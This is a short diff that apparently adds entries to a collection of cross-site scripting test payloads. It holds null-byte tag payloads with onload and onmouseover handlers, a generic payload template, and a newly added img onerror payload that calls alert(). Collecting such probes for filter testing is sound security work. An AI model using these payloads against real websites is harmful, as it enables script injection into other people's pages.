@@ -11,3 +11,8 @@ We yeetin these in here
 <svg %00 onload="alert()"
 <textarea %00 onmouseover="alert()">
 The payload structure : <tagname %00 onxxx="alert()"> => XSS
+
+
+<style>
+<img src="o.O" onerror=alert(`samwashere`)>
+%0
